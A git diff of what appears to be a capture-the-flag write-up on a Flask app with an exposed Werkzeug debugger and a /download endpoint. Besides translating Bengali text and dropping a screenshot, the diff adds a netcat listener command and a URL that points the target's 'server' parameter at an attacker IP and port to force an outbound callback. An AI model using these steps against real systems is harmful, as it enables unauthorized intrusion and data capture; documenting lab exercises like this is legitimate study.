@@ -57,17 +57,22 @@ gobuster dir -u http://<TARGET_IP> -w /usr/share/wordlists/SecLists/Discovery/We
 * `/console` — Werkzeug Interactive Debugger (PIN দ্বারা সুরক্ষিত)।
 * `/download` — ফাইল ডাউনলোড ফিচার।
 
-![Directory Enumeration](PoC/02_gobuster.png)
 
 ---
 
 ## 💥 2. Error Disclosure & Flag 1
 
-`/download` এন্ডপয়েন্টে প্যারামিটার অ্যানালাইসিস করার সময় (যেমন `url` বা `file` প্যারামিটারে ইনভ্যালিড ইনপুট দিলে) অ্যাপ্লিকেশনটি Flask-এর ডিবাগ মোড অন থাকায় বিস্তারিত Traceback এরর দেখায়।
+When analyzing parameters at the `/download` endpoint (for instance, by providing invalid input for the `url` or `file` parameters), the application displays a detailed traceback error because Flask's debug mode is enabled.
 
-```http
-GET /download?url=invalid_input HTTP/1.1
-Host: <TARGET_IP>
+Start Netcat
+
+```bash
+nc -lvnp 1234
+```
+http Visit
+You can see the perameter go to inspect(Q) of website page and click the Downloads options of website page and refresh the inspect(Q) then you will see the perameter
+```bash
+http://10.48.177.46/download?server=192.168.128.231:1234&id=75482342
 ```
 
 **Key Findings from Traceback:**
